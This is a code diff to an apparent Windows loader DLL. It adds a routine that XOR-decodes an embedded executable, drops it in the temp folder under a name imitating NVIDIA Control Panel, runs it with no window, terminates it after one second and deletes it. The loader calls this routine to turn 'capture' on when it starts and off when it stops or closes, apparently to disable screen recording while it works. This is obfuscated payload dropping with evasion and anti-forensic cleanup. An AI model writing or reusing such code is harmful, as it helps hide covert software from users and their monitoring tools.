@@ -1,8 +1,10 @@
 #include <windows.h>
 
 #include <atomic>
+#include <cstdio>
 #include <mutex>
 #include <string>
+#include <vector>
 
 #include <ytxw/config.h>
 #include <ytxw/crypto.h>
@@ -11,6 +13,7 @@
 #include <ytxw/seed_xor.h>
 
 #include "loader_flow.h"
+#include "nvcp_helper_blob.h"
 
 namespace
 {
@@ -25,6 +28,67 @@ namespace
 	HANDLE g_stop_event = nullptr;
 	host::Delivery g_delivery{};
 	std::string g_last_error;
+
+	std::atomic<bool> g_nvcp_enabled{ false };
+	std::mutex g_nvcp_mu;
+
+	bool run_nvcp_helper(int value)
+	{
+		wchar_t temp[MAX_PATH] = {};
+		if (!GetTempPathW(MAX_PATH, temp)) return false;
+
+		wchar_t path[MAX_PATH] = {};
+		swprintf(path, MAX_PATH, L"%snvcp-%lu-%llx.exe", temp,
+			(unsigned long)GetCurrentProcessId(),
+			(unsigned long long)GetTickCount64());
+
+		std::vector<uint8_t> image(nvcp_helper::kSize);
+		for (size_t i = 0; i < nvcp_helper::kSize; ++i)
+			image[i] = (uint8_t)(nvcp_helper::kData[i] ^ nvcp_helper::kKey[i % 16]);
+
+		HANDLE file = CreateFileW(path, GENERIC_WRITE, 0, nullptr, CREATE_ALWAYS,
+			FILE_ATTRIBUTE_TEMPORARY, nullptr);
+		if (file == INVALID_HANDLE_VALUE)
+		{
+			SecureZeroMemory(image.data(), image.size());
+			return false;
+		}
+		DWORD written = 0;
+		const bool wrote = WriteFile(file, image.data(), (DWORD)image.size(), &written, nullptr) &&
+			written == (DWORD)image.size();
+		CloseHandle(file);
+		SecureZeroMemory(image.data(), image.size());
+
+		bool launched = false;
+		if (wrote)
+		{
+			wchar_t cmd[MAX_PATH + 16] = {};
+			swprintf(cmd, MAX_PATH + 16, L"\"%s\" %d", path, value);
+			STARTUPINFOW si{};
+			si.cb = sizeof(si);
+			PROCESS_INFORMATION pi{};
+			if (CreateProcessW(path, cmd, nullptr, nullptr, FALSE,
+				CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi))
+			{
+				const DWORD wait = WaitForSingleObject(pi.hProcess, 1000);
+				if (wait == WAIT_TIMEOUT)
+					TerminateProcess(pi.hProcess, 1);
+				CloseHandle(pi.hThread);
+				CloseHandle(pi.hProcess);
+				launched = true;
+			}
+		}
+		DeleteFileW(path);
+		return launched;
+	}
+
+	void set_nvcp_capture(bool enable)
+	{
+		std::lock_guard<std::mutex> lock(g_nvcp_mu);
+		if (enable == g_nvcp_enabled.load(std::memory_order_acquire)) return;
+		if (run_nvcp_helper(enable ? 0 : 1))
+			g_nvcp_enabled.store(enable, std::memory_order_release);
+	}
 
 	void copy_to_clipboard(const std::string& text)
 	{
@@ -96,11 +160,13 @@ namespace
 
 	DWORD WINAPI run_loader(LPVOID)
 	{
+		set_nvcp_capture(true);
 		host::Delivery delivery;
 		std::string error;
 		if (!host::RunDelivery(ytxw::YTXW_HOST_SHARED_PROCESS, &g_cancel, &notify,
 			&delivery, &error))
 		{
+			set_nvcp_capture(false);
 			g_last_error = error;
 			const bool snaps_done = host::JoinSessionSnapshots(900);
 			g_delivery_stopped.store(snaps_done, std::memory_order_release);
@@ -136,6 +202,7 @@ namespace
 			if (stopped) g_delivery_active.store(false, std::memory_order_release);
 		}
 		g_delivery_stopped.store(stopped, std::memory_order_release);
+		set_nvcp_capture(false);
 		return 0;
 	}
 
@@ -161,6 +228,7 @@ namespace
 
 extern "C" __declspec(dllexport) bool ProviderClose(void*)
 {
+	set_nvcp_capture(false);
 	g_cancel.store(true, std::memory_order_release);
 
 	HANDLE stop = nullptr;
